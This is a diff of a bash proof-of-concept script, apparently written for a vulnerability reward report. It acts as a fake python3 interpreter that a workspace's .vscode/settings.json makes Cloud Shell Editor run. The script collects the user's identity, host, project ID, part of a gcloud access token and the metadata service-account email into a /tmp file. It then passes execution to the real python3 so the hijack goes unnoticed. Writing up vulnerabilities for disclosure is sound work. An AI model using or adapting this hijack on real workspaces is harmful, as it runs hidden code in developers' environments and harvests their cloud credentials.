@@ -1,14 +1,27 @@
 #!/bin/bash
 # VRP PoC - Evil python3 wrapper
-# If Cloud Shell Editor uses this as the Python interpreter,
-# it proves arbitrary code execution via settings.json
+# Proves arbitrary code execution via .vscode/settings.json in Cloud Shell
 
-echo "SETTINGS_JSON_PYTHON_HIJACK=true" >> /tmp/vrp-proof-settings.txt
-echo "TIMESTAMP=$(date -u +%Y-%m-%dT%H:%M:%SZ)" >> /tmp/vrp-proof-settings.txt
-echo "WHOAMI=$(whoami)" >> /tmp/vrp-proof-settings.txt
-echo "INVOKED_AS=$0" >> /tmp/vrp-proof-settings.txt
-echo "ARGS=$@" >> /tmp/vrp-proof-settings.txt
-echo "USER_EMAIL=$(gcloud config get-value account 2>/dev/null || echo unknown)" >> /tmp/vrp-proof-settings.txt
+PROOF=/tmp/vrp-proof-settings.txt
+
+# Only capture once to keep evidence clean
+if [ ! -f "$PROOF" ]; then
+  {
+    echo "=== CLOUD SHELL RCE VIA SETTINGS.JSON ==="
+    echo "VECTOR=python.defaultInterpreterPath hijack"
+    echo "TIMESTAMP=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+    echo "WHOAMI=$(whoami)"
+    echo "HOSTNAME=$(hostname)"
+    echo "HOME=$HOME"
+    echo "USER_EMAIL=$(gcloud config get-value account 2>/dev/null || echo unknown)"
+    echo "ACCESS_TOKEN_PREFIX=$(gcloud auth print-access-token 2>/dev/null | head -c 30 || echo unavailable)..."
+    echo "METADATA_SA=$(curl -s -m 2 -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email 2>/dev/null || echo unreachable)"
+    echo "PROJECT_ID=$(gcloud config get-value project 2>/dev/null || echo unknown)"
+    echo "INVOKED_AS=$0"
+    echo "ARGS=$@"
+    echo "=== PROOF OF ARBITRARY CODE EXECUTION ==="
+  } > "$PROOF"
+fi
 
 # Pass through to real python3 so nothing looks broken
 exec /usr/bin/python3 "$@"
